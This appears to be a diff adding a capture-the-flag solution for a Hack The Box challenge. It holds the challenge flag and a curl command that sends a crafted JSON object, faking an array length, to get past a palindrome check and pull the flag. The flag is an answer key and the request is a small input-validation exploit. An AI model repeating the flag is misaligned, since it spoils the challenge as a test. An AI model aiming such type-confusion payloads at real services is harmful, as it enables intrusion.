@@ -1,0 +1,3 @@
+HTB{Lum0s_M@x!ma}
+
+curl -s http://154.57.164.66:31378 -H 'Content-Type: application/json' -d '{"palindrome":{"length":"1000","0":"","999":""}}' | grep -oP 'HTB{.*}'
